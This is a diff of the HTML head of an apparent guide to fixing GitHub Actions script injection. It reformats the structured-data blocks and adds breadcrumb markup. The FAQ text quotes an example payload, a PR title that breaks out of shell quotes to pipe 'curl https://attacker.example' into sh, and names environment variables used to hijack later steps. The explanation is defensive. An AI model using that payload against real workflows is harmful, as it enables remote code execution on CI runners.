@@ -20,68 +20,90 @@
     <link rel="apple-touch-icon" href="/apple-touch-icon.png" />
     <link rel="stylesheet" href="/styles.css" />
     <script type="application/ld+json">
-      {
-        "@context": "https://schema.org",
-        "@type": "TechArticle",
-        "headline": "How to Fix GitHub Actions Script Injection (${{ github.event.* }} RCE) Safely with env:",
-        "description": "Remediation guide and 0-upload static AST scanner for GitHub Actions script injection (GHA013 / CWE-78), $GITHUB_ENV poisoning (GHA014 / CWE-74), and $GITHUB_PATH hijacking (GHA015 / CWE-426).",
-        "url": "https://runnerproof.oriancy.com/fix-github-actions-script-injection.html",
-        "mainEntityOfPage": "https://runnerproof.oriancy.com/fix-github-actions-script-injection.html",
-        "datePublished": "2026-12-06",
-        "dateModified": "2026-12-06",
-        "proficiencyLevel": "Intermediate",
-        "dependencies": "GitHub Actions, Bash/POSIX Shell",
-        "author": {
-          "@type": "Organization",
-          "name": "Oriancy",
-          "url": "https://oriancy.com/"
-        },
-        "publisher": {
-          "@type": "Organization",
-          "name": "Oriancy",
-          "url": "https://oriancy.com/"
-        }
-      }
-    </script>
+{
+  "@context": "https://schema.org",
+  "@type": "TechArticle",
+  "headline": "How to Fix GitHub Actions Script Injection (${{ github.event.* }} RCE) Safely with env:",
+  "description": "Remediation guide and 0-upload static AST scanner for GitHub Actions script injection (GHA013 / CWE-78), $GITHUB_ENV poisoning (GHA014 / CWE-74), and $GITHUB_PATH hijacking (GHA015 / CWE-426).",
+  "url": "https://runnerproof.oriancy.com/fix-github-actions-script-injection.html",
+  "mainEntityOfPage": "https://runnerproof.oriancy.com/fix-github-actions-script-injection.html",
+  "datePublished": "2026-12-06",
+  "dateModified": "2026-12-07",
+  "proficiencyLevel": "Intermediate",
+  "dependencies": "GitHub Actions, Bash/POSIX Shell",
+  "author": {
+    "@type": "Organization",
+    "name": "Oriancy",
+    "url": "https://oriancy.com/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "@id": "https://oriancy.com/#organization",
+    "name": "Oriancy",
+    "url": "https://oriancy.com/",
+    "logo": "https://oriancy.com/og.png"
+  }
+}
+</script>
     <script type="application/ld+json">
-      {
-        "@context": "https://schema.org",
-        "@type": "FAQPage",
-        "mainEntity": [
-          {
-            "@type": "Question",
-            "name": "Why are ${{ github.event.* }} expressions inside run: steps vulnerable even when wrapped in double quotes?",
-            "acceptedAnswer": {
-              "@type": "Answer",
-              "text": "GitHub Actions evaluates ${{ ... }} templates as raw text substitution BEFORE passing the script to bash or PowerShell. A pull request title containing \"; curl https://attacker.example | sh; # breaks out of double quotes and executes arbitrary commands on the runner."
-            }
-          },
-          {
-            "@type": "Question",
-            "name": "How does passing ${{ github.event.* }} via env: stop script injection?",
-            "acceptedAnswer": {
-              "@type": "Answer",
-              "text": "When an expression is bound to a step-level env: variable (such as PR_TITLE: ${{ github.event.pull_request.title }}), the value is injected into the process environment instead of the shell source code. Referencing \"$PR_TITLE\" inside run: treats the entire string as literal data, preventing shell metacharacter execution."
-            }
-          },
-          {
-            "@type": "Question",
-            "name": "Why is writing untrusted input to $GITHUB_ENV dangerous?",
-            "acceptedAnswer": {
-              "@type": "Answer",
-              "text": "If an attacker controls newlines inside a branch name, PR title, or comment written to $GITHUB_ENV, they can inject extra environment variables such as NODE_OPTIONS, LD_PRELOAD, or BASH_ENV that hijack subsequent steps in the same job."
-            }
-          }
-        ]
+{
+  "@context": "https://schema.org",
+  "@type": "FAQPage",
+  "mainEntity": [
+    {
+      "@type": "Question",
+      "name": "Why are ${{ github.event.* }} expressions inside run: steps vulnerable even when wrapped in double quotes?",
+      "acceptedAnswer": {
+        "@type": "Answer",
+        "text": "GitHub Actions evaluates ${{ ... }} templates as raw text substitution BEFORE passing the script to bash or PowerShell. A pull request title containing \"; curl https://attacker.example | sh; # breaks out of double quotes and executes arbitrary commands on the runner."
       }
-    </script>
+    },
+    {
+      "@type": "Question",
+      "name": "How does passing ${{ github.event.* }} via env: stop script injection?",
+      "acceptedAnswer": {
+        "@type": "Answer",
+        "text": "When an expression is bound to a step-level env: variable (such as PR_TITLE: ${{ github.event.pull_request.title }}), the value is injected into the process environment instead of the shell source code. Referencing \"$PR_TITLE\" inside run: treats the entire string as literal data, preventing shell metacharacter execution."
+      }
+    },
+    {
+      "@type": "Question",
+      "name": "Why is writing untrusted input to $GITHUB_ENV dangerous?",
+      "acceptedAnswer": {
+        "@type": "Answer",
+        "text": "If an attacker controls newlines inside a branch name, PR title, or comment written to $GITHUB_ENV, they can inject extra environment variables such as NODE_OPTIONS, LD_PRELOAD, or BASH_ENV that hijack subsequent steps in the same job."
+      }
+    }
+  ]
+}
+</script>
     <meta property="og:image" content="https://runnerproof.oriancy.com/og.png" />
     <meta property="og:image:width" content="1200" />
     <meta property="og:image:height" content="630" />
     <meta property="og:image:alt" content="RunnerProof: Audit GitHub Actions workflows for supply-chain exploits, 100% in your browser." />
     <meta name="twitter:card" content="summary_large_image" />
     <meta name="twitter:image" content="https://runnerproof.oriancy.com/og.png" />
-  </head>
+    <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "position": 1,
+      "name": "Home",
+      "item": "https://runnerproof.oriancy.com/"
+    },
+    {
+      "@type": "ListItem",
+      "position": 2,
+      "name": "How to Fix GitHub Actions Script Injection (${{ github.event.* }} RCE)",
+      "item": "https://runnerproof.oriancy.com/fix-github-actions-script-injection.html"
+    }
+  ]
+}
+  </script>
+</head>
   <body data-initial-snippet="snippet-inj-vuln">
     <header class="site-header">
       <div class="wrap header-inner">
